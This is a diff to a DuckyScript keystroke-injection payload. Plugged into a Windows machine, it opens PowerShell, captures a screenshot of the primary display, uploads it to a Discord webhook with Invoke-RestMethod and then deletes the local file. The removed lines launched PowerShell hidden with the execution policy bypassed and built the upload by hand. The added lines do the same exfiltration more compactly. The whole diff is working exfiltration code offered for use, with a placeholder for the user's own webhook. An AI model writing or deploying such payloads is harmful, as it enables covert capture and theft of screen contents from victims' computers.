@@ -7,48 +7,32 @@ REM REPLACE THE WEBHOOK URL WITH YOUR OWN!
 DELAY 2000
 GUI r
 DELAY 500
-STRING powershell -WindowStyle Hidden -ExecutionPolicy Bypass
+STRING powershell
 ENTER
 DELAY 1000
-STRING $webhook = "YOUR_DISCORD_WEBHOOK_URL_HERE";
+STRING Add-Type -AssemblyName System.Windows.Forms,System.Drawing
 ENTER
-REM Take screenshot
-STRING Add-Type -AssemblyName System.Windows.Forms,System.Drawing;
+STRING $screen=[System.Windows.Forms.Screen]::PrimaryScreen.Bounds
 ENTER
-STRING $screens = [System.Windows.Forms.Screen]::AllScreens;
+STRING $bmp=New-Object System.Drawing.Bitmap $screen.Width,$screen.Height
 ENTER
-STRING $bounds = $screens[0].Bounds;
+STRING $graphics=[System.Drawing.Graphics]::FromImage($bmp)
 ENTER
-STRING $bmp = New-Object System.Drawing.Bitmap $bounds.Width, $bounds.Height;
+STRING $graphics.CopyFromScreen($screen.Location,[System.Drawing.Point]::Empty,$screen.Size)
 ENTER
-STRING $graphics = [System.Drawing.Graphics]::FromImage($bmp);
+STRING $file="$env:TEMP\screenshot.png"
 ENTER
-STRING $graphics.CopyFromScreen($bounds.Location, [System.Drawing.Point]::Empty, $bounds.Size);
+STRING $bmp.Save($file)
 ENTER
-STRING $filepath = "$env:TEMP\screenshot.png";
+STRING $bmp.Dispose()
 ENTER
-STRING $bmp.Save($filepath);
+STRING $graphics.Dispose()
 ENTER
-STRING $graphics.Dispose();
+STRING $w='YOUR_DISCORD_WEBHOOK_URL_HERE'
 ENTER
-STRING $bmp.Dispose();
+STRING Invoke-RestMethod -Uri $w -Method Post -Form @{file=Get-Item $file}
 ENTER
-REM Send to Discord
-STRING $fileContent = [System.IO.File]::ReadAllBytes($filepath);
-ENTER
-STRING $boundary = [System.Guid]::NewGuid().ToString();
-ENTER
-STRING $LF = "`r`n";
-ENTER
-STRING $bodyLines = ("--$boundary$LF", "Content-Disposition: form-data; name=`"file`"; filename=`"screenshot.png`"$LF", "Content-Type: application/octet-stream$LF$LF") -join '';
-ENTER
-STRING $bodyEnd = "$LF--$boundary--$LF";
-ENTER
-STRING $bodyBytes = [System.Text.Encoding]::UTF8.GetBytes($bodyLines) + $fileContent + [System.Text.Encoding]::UTF8.GetBytes($bodyEnd);
-ENTER
-STRING Invoke-RestMethod -Uri $webhook -Method Post -ContentType "multipart/form-data; boundary=$boundary" -Body $bodyBytes;
-ENTER
-STRING Remove-Item $filepath;
+STRING Remove-Item $file
 ENTER
 STRING exit
 ENTER
